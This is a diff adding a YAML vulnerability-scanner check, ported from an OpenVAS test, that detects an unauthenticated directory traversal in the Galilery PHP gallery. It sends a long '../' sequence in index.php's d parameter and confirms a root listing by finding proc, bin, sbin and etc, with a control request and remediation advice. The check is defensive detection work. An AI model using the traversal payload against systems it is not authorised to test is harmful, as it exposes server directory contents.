@@ -1,0 +1,160 @@
+# Galilery index.php directory parameter traversal (no CVE)
+#
+# Galilery (SourceForge "galilery", a PHP image gallery) builds the gallery
+# listing from the directory named by the "d" parameter of index.php with no
+# check on the value, so a ../ sequence lists any directory the web server
+# user can read, for example the root of the file system.
+#
+# Detection (benign, read-only), for each usual folder (/galilery, web root):
+#   1. GET <dir>/index.php must answer 200 and carry a Galilery marker.
+#   2. GET <dir>/index.php?pg=1&d=<18 x ../> must answer 200 with the names
+#      proc, bin, sbin and etc, the entries of the root of a Linux file system.
+#   3. A control request (same vector, an absent random directory) must not
+#      list them and must answer with the same HTTP status (fail-closed).
+#
+# Improvements over the reference check (2011/gb_galilery_46506.nasl):
+#   - The four entries must all be present as whole words, and the control
+#     request keeps a server that lists the same names for every request, or
+#     answers any d value with a fixed page, from being reported.
+#   - Only the status and the confirmed entry names reach the finding, never
+#     the page body.
+#
+# Ported from OpenVAS/Greenbone NVT 2011/gb_galilery_46506.nasl
+# (OID 1.3.6.1.4.1.25623.1.0.103094, GPL-2.0-only).
+uid: 5d1c8f64-37a0-4e0b-9e55-2b6c91a4f7d2
+name: "Galilery index.php directory parameter traversal"
+description: |
+  Tests Galilery, a PHP image gallery, for the unauthenticated directory
+  traversal in the d parameter of index.php, which selects the directory the
+  gallery lists. Under the usual folders (/galilery, the web root) the feed
+  first checks that index.php is a Galilery page, then requests it with d set
+  to a ../ sequence that climbs to the root of the file system. The names
+  proc, bin, sbin and etc in the reply confirm that the root directory was
+  listed. A control request for an absent random directory through the same
+  vector must not list them, so a server that answers every request with the
+  same content is not reported. Only the directory names are read.
+cves: []
+severity: medium
+category: file-read
+confidence_base: 0.30
+tags: [galilery, php, directory-traversal, path-traversal, file-read, unauthenticated]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.securityfocus.com/bid/46506"
+  # OpenVAS/Greenbone NASL 2011/gb_galilery_46506.nasl (GPL-2.0-only)
+
+steps:
+  # ── Loop group: every following step runs once per folder.
+  - id: init-base-r
+    action: set_var
+    var_name: base_r
+    var_value: {status: 0, body: ""}
+    loop:
+      var: t
+      over:
+        - {d: "/galilery"}
+        - {d: ""}
+
+  - id: init-probe-r
+    action: set_var
+    var_name: probe_r
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctrl-r
+    action: set_var
+    var_name: ctrl_r
+    var_value: {status: 0, body: ""}
+
+  - id: init-listed
+    action: set_var
+    var_name: listed
+    var_value: false
+
+  - id: init-verdict
+    action: set_var
+    var_name: verdict
+    var_value: ""
+
+  - id: init-ctrl-listed
+    action: set_var
+    var_name: ctrl_listed
+    var_value: false
+
+  - id: build-requests
+    action: script
+    code: |
+      let up = "../../../../../../../../../../../../../../../../../../";
+      let r = #{};
+      r.base = t.d + "/index.php";
+      r.probe = t.d + "/index.php?pg=1&d=" + up;
+      r.ctrl = t.d + "/index.php?pg=1&d=" + up + "noctis-absent-" + oob_token + "/";
+      r
+    store_as: rq
+
+  - id: base-page
+    action: http_request
+    method: GET
+    path: "{{rq.base}}"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: base_r
+
+  - id: probe
+    action: http_request
+    method: GET
+    path: "{{rq.probe}}"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: 'base_r.status == 200 && (stridx(base_r.body, "ximo Galilery</a>") >= 0 || stridx(base_r.body, "<b>By Ceritium") >= 0 || stridx(base_r.body, "//galilery.sourceforge.net/") >= 0)'
+    store_as: probe_r
+
+  # The four entries of the root of a Linux file system, as whole words.
+  - id: probe-listing
+    action: script
+    code: |
+      probe_r.status == 200 && ereg("\\bproc\\b", probe_r.body) && ereg("\\bbin\\b", probe_r.body) && ereg("\\bsbin\\b", probe_r.body) && ereg("\\betc\\b", probe_r.body)
+    store_as: listed
+
+  - id: control
+    action: http_request
+    method: GET
+    path: "{{rq.ctrl}}"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: "listed == true"
+    store_as: ctrl_r
+
+  - id: control-listing
+    action: script
+    code: |
+      ctrl_r.status == 200 && ereg("\\bproc\\b", ctrl_r.body) && ereg("\\bbin\\b", ctrl_r.body) && ereg("\\bsbin\\b", ctrl_r.body) && ereg("\\betc\\b", ctrl_r.body)
+    condition: "listed == true"
+    store_as: ctrl_listed
+
+  - id: verdict
+    action: script
+    code: |
+      if listed == true && ctrl_r.status == probe_r.status && ctrl_listed == false { "CONFIRMED" } else { "" }
+    store_as: verdict
+
+  - id: report
+    action: match
+    source: verdict
+    pattern: "^CONFIRMED$"
+    on_match:
+      finding:
+        title: "Galilery index.php directory parameter traversal"
+        description: "An unauthenticated request to Galilery with the d parameter set to a ../ sequence returned a listing of the root of the file system (the entries proc, bin, sbin and etc), while the same request for an absent directory did not. The same flaw lists any other directory the web server user can read."
+        remediation: "Update or remove Galilery: make index.php accept only directories below the gallery root, and reject any d value that contains .. or an absolute path."
+        confidence_delta: 0.55
+        qod: 75
+        evidence: "{{rq.probe}} returned the entries proc, bin, sbin and etc of the root directory; control for an absent directory did not list them"
+      stop: true
